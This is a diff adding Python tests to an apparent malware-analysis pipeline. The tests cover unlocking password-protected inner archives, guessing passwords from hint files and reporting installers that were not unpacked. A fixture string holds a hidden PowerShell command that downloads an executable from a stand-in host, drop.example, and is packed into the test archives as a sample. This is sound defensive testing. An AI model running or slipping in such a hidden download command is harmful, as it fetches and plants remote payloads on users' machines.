@@ -392,3 +392,138 @@ def test_target_list_shows_the_extracted_image_contents(tmp_path):
     (root / "autoplay.exe").write_bytes(b"MZ")
     (root / "Adobe 2026" / "Set-up.exe").write_bytes(b"MZ")
     assert pipeline.list_runnable_targets(job)[:2] == [str(Path("Adobe 2026") / "Set-up.exe"), "autoplay.exe"]
+
+
+# ---------------------------------------------------------------- locked inner archives and refused installers
+def _locked_zip(path: Path, name: str, content: bytes, password: str) -> Path:
+    """A zip with the classic ZipCrypto cipher. zipfile can read such files but not write them."""
+    import struct
+    import zlib
+    crc_table = []
+    for i in range(256):
+        for _ in range(8):
+            i = (i >> 1) ^ (0xEDB88320 if i & 1 else 0)
+        crc_table.append(i)
+
+    def crc_step(crc, b):
+        return (crc >> 8) ^ crc_table[(crc ^ b) & 0xFF]
+
+    keys = [0x12345678, 0x23456789, 0x34567890]
+
+    def update(b):
+        keys[0] = crc_step(keys[0], b)
+        keys[1] = ((keys[1] + (keys[0] & 0xFF)) * 134775813 + 1) & 0xFFFFFFFF
+        keys[2] = crc_step(keys[2], keys[1] >> 24)
+
+    for ch in password.encode():
+        update(ch)
+    crc = zlib.crc32(content)
+    enc = bytearray()
+    for b in bytes(11) + bytes([crc >> 24]) + content:
+        t = (keys[2] | 2) & 0xFFFF
+        enc.append(b ^ (((t * (t ^ 1)) >> 8) & 0xFF))
+        update(b)
+    n = name.encode()
+    fields = (20, 1, 0, 0, 0x21, crc, len(enc), len(content), len(n), 0)
+    local = b"PK\x03\x04" + struct.pack("<HHHHHIIIHH", *fields) + n
+    central = b"PK\x01\x02" + struct.pack("<HHHHHHIIIHHHHHII", 20, *fields, 0, 0, 0, 0, 0) + n
+    end = b"PK\x05\x06" + struct.pack("<HHHHIIH", 0, 0, 1, 1, len(central), len(local) + len(enc), 0)
+    path.write_bytes(local + bytes(enc) + central + end)
+    return path
+
+
+SCRIPT = b"powershell -WindowStyle Hidden Invoke-WebRequest https://drop.example/a.exe\r\n"
+
+
+def test_locked_zip_helper_is_a_real_zip(tmp_path):
+    z = _locked_zip(tmp_path / "a.zip", "run.bat", SCRIPT, "2025")
+    with zipfile.ZipFile(z) as zf:
+        assert zf.read("run.bat", pwd=b"2025") == SCRIPT
+    assert pipeline._archive_opens("", z, "") is False
+    assert pipeline._archive_opens("", z, "wrong") is False
+    assert pipeline._archive_opens("", z, "2025") is True
+
+
+@pytest.mark.parametrize("hint", [("Password.txt", "Password: 2025\n"), ("pass 2025.txt", "read me"),
+                                  ("oku.txt", "Arşiv şifresi = '2025'"), (None, None)])
+def test_locked_inner_archive_is_opened_with_the_password_that_comes_along(tmp_path, run_job, monkeypatch, hint):
+    monkeypatch.setattr(sbm, "seven_zip_path", lambda: "")
+    folder = tmp_path / "Setup"
+    folder.mkdir()
+    _locked_zip(folder / "files.zip", "run.bat", SCRIPT, "2025" if hint[0] else "infected")
+    if hint[0]:
+        (folder / hint[0]).write_text(hint[1], encoding="utf-8")
+    job = run_job(folder)
+    assert job.state["not_unpacked"] == []
+    assert any(s["rel"].endswith("run.bat") for s in job.state["static"])
+    assert not any("2025" in line["msg"] for line in job.state["log"] if "şifre" in line["msg"])
+
+
+def test_locked_inner_archive_that_cannot_be_opened_is_a_note(tmp_path, run_job, monkeypatch):
+    monkeypatch.setattr(sbm, "seven_zip_path", lambda: "")
+    folder = tmp_path / "Setup"
+    folder.mkdir()
+    _locked_zip(folder / "files.zip", "run.bat", SCRIPT, "k7-unknown")
+    (folder / "readme.txt").write_text("This archive is password protected. Password required.")
+    job = run_job(folder)
+    assert job.state["not_unpacked"] == [{"name": "files.zip", "why": "locked"}]
+    assert job.state["verdict"]["level"] == "yellow"
+    assert any("files.zip" in n and "şifreli" in n for n in job.state["verdict"]["notes"])
+
+
+def test_password_words_are_told_from_ordinary_text(tmp_path):
+    job = bare_job(tmp_path)
+    (tmp_path / "a.txt").write_text("Password protected archive. The password is hunter2.\npass 1234 | PW: \"x y\"\npassword required")
+    (tmp_path / "b.nfo").write_text("Parola → gizli_99")
+    got = pipeline._password_candidates(job, tmp_path)
+    assert got[0] == "infected" and {"hunter2", "1234", "gizli_99"} <= set(got)
+    assert not {"protected", "required"} & set(got)
+
+
+def test_outer_zip_with_the_usual_password(tmp_path, run_job, monkeypatch):
+    monkeypatch.setattr(sbm, "seven_zip_path", lambda: "")
+    job = run_job(_locked_zip(tmp_path / "s.zip", "run.bat", SCRIPT, "infected"))
+    assert job.state["stages"]["extract"]["status"] == "done"
+    job = run_job(_locked_zip(tmp_path / "t.zip", "run.bat", SCRIPT, "else"))
+    assert job.state["status"] == "error" and "şifre" in job.state["stages"]["extract"]["msg"].lower()
+
+
+@pytest.mark.skipif(not sbm.seven_zip_path(), reason="7-Zip not installed")
+@pytest.mark.parametrize("extra", [["-mhe=on"], []])
+def test_locked_inner_7z_uses_the_password_file(tmp_path, run_job, extra):
+    folder = tmp_path / "Setup"
+    folder.mkdir()
+    bat = tmp_path / "run.bat"
+    bat.write_bytes(SCRIPT)
+    subprocess.run([sbm.seven_zip_path(), "a", "-p2025", *extra, str(folder / "files.7z"), str(bat)], capture_output=True, check=True)
+    job = run_job(folder)
+    assert job.state["not_unpacked"] == [{"name": "files.7z", "why": "locked"}]
+    (folder / "Password 2025.txt").write_text("")
+    job = run_job(folder)
+    assert job.state["not_unpacked"] == []
+    assert any(s["rel"].endswith("run.bat") for s in job.state["static"])
+
+
+def test_an_installer_that_unpacks_too_big_does_not_end_the_analysis(tmp_path, run_job, monkeypatch):
+    def refuse(*a, **k):
+        raise pipeline.PipelineError("çok büyük")
+    monkeypatch.setattr(pipeline, "_unpack_one_installer", refuse)
+    folder = tmp_path / "Setup"
+    folder.mkdir()
+    (folder / "setup.msi").write_bytes(b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"x" * 100)
+    job = run_job(folder)
+    assert job.state["status"] != "error"
+    assert job.state["not_unpacked"] == [{"name": "setup.msi", "why": "too_big"}]
+    assert any("setup.msi" in n for n in job.state["verdict"]["notes"])
+
+
+def test_static_analysis_says_how_many_candidates_it_left_out(tmp_path, run_job, monkeypatch):
+    monkeypatch.setattr(pipeline, "STATIC_MAX_FILES", 5)
+    folder = tmp_path / "many"
+    folder.mkdir()
+    for i in range(8):
+        (folder / f"s{i}.bat").write_text(f"echo {i}")
+    job = run_job(folder)
+    assert len(job.state["static"]) == 5
+    assert job.state["static_left_out"] == {"files": 3, "programs": 0}
+    assert "3 aday" in job.state["stages"]["static"]["msg"]
